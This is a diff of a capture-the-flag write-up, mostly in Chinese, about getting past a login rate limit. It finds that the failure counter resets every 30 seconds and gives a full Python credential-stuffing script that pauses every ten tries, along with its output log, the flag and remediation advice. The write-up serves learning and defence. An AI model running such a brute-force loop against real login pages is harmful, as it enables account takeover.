@@ -33,26 +33,35 @@ Can you bypass the rate limit, log in, and capture the flag?
 
 ## 3. Analysis
 
-首先根据題目觀察到它用 IP 來看檢測帳號密碼的錯誤次數跟測試速度，所以我就先在burp suite嘗試用`X-FORDWORD-FOR:` 來更改 IP，但發現行不通，於是我去看題目提供的原始碼。
-```bash
+首先根據題目敘述，網站會依據 IP 計算登入錯誤次數與請求頻率。我先在 Burp Suite Intruder 中嘗試透過偽造 `X-Forwarded-For` 標頭來繞過來源 IP 限制，但測試後發現無效，因此決定直接檢視題目提供的 `app.py` 原始碼。
+
+在原始碼中發現後端直接使用：
+```python
+client_ip = request.remote_addr
+```
+直接抓去 client 的 IP ，並不是讀取 Header 中的資訊。
+
+後來看到以下關鍵程式碼
+```python
 MAX_REQUESTS = 10      # max failed attempts before a user is locked out
 EPOCH_DURATION = 30     # timeframe for failed attempts (in seconds)
 LOCKOUT_DURATION = 120      # duration a user will be locked out for (in seconds)
 ```
 
-發現只要30秒內嘗試10次以內就不會被鎖定120秒，所以我們可以寫一個python腳本來自動攻擊。
+發現只要30秒內嘗試不超過10次就不會被鎖定120秒，所以我們可以寫一個python腳本繞過以上規則來自動攻擊。
 
 ---
 
 ## 4. Exploitation
+攻擊腳本執行邏輯如下：
  1. read account and password
- 2. fill in respone
- 3. chck respone if it's right
+ 2. Send POST request
+ 3. check respone if it's right
  4. if tried times till 9 then break for 30s
  5. new round
 
 ### 4.1 read account and password
-```bash
+```python
 # 1. read account and password
 with open("CTF/creds-dump.txt", "r") as f:
     creds = f.readlines()
@@ -64,9 +73,9 @@ with open("CTF/creds-dump.txt", "r") as f:
 
 
 
-### 4.2 fill in respone
-```bash
-# 2. fill in respone
+### 4.2 Send POST request
+```python
+# 2. Send POST request
 data={
     "username":acc,
     "password":pwd
@@ -74,39 +83,40 @@ data={
 response=requests.post(url,data=data)
 ```
 
-### 4.3 chck respone if it's right
+### 4.3 check respone if it's right
+透過觀察一般登入失敗的頁面長度固定為 928 bytes，因此以回傳長度變化作為判斷登入成功的依據。
 
-```bash
-# 3. chck respone if it's right
+```python
+# 3. check respone if it's right
 if(len(response.text)!=928):
     print(f"{acc} {pwd} success")
     break
 print(f"{acc} {pwd} {len(response.text)} faild")
 ```
 
-### 4.4 check tries times
-
-```bash
+### 4.4 check tried times
+```python
 # 4. check counter
 counter+=1
 if(counter==10): 
     time.sleep(31)
-    counterer=0
+    counter=0
 ```
 
 ### 4.5 final code
 
-```bash
+```python
 import requests
 import time
 
 # 1. read acc and password
-# 2. fill in respone
-# 3. chck respone if it's right
+# 2. Send POST request
+# 3. check respone if it's right
 # 4. if tries time until 9 times then break for 30s
 # 5. new round
 
 url="http://xebec.cylabacademy.net:20786/login"
+counter=0
 
 with open("CTF/creds-dump.txt", "r") as f:
     
@@ -117,14 +127,14 @@ with open("CTF/creds-dump.txt", "r") as f:
         acc,pwd=creds[i].split(";")  
         pwd=pwd.replace("\n","")
         
-        # 2. fill in respone
+        # 2. Send POST request
         data={
             "username":acc,
             "password":pwd
         }
         response=requests.post(url,data=data)
 
-        # 3. chck respone if it's right
+        # 3. check respone if it's right
         if(len(response.text)!=928):
             print(f"{acc} {pwd} success")
             break
@@ -136,8 +146,12 @@ with open("CTF/creds-dump.txt", "r") as f:
             time.sleep(31)
             counter=0
 ```
-Out put
+
+Output:
+
 <details>
+<summary>展開腳本執行結果</summary>
+
 ```bash
 rora winner1 928 faild
 birendra rumble 928 faild
@@ -213,6 +227,7 @@ tenille lambert success
 ```
 </details>
 
+
 ### 4.6 Flag Retrieval
 最後登入帳號之後，就可以看到flag了。
 
@@ -227,14 +242,19 @@ academy{f00l_7h4t_l1m1t3r_183a66ba}
 ---
 
 ## 6. Lessons Learned
+ 
+- 學習使用 Python Requests 套件
 
-- 
--
--
+- 了解 X-Forwarded-For 與實際客戶端 IP 的差異，以及後端取得來源 IP 的方式。
+
+- 了解 Rate Limiting 與 Lockout 的運作原理，以及登入限制機制可能存在的設計缺陷。
+
+- 了解閱讀網站原始碼的重要性，相較於盲目嘗試攻擊方法，分析程式邏輯能更有效地找出問題。
 
 
----
+## 7. Remediation  
+他的防禦機制缺點在於試錯的成本太小了，只要30秒就可以重置次數，而且重製之後沒有累計處罰，導致可以在短時間內多次嘗試而破解。
 
-## References
-
-- https://medium.com/@CyberCracker27/sql-map1-picoctf-2026-write-up-d51eccd67d8f
+### 補救措施:
+- 增加單一 IP 的跨輪檢測
+- 增加驗證碼，增加破解難度
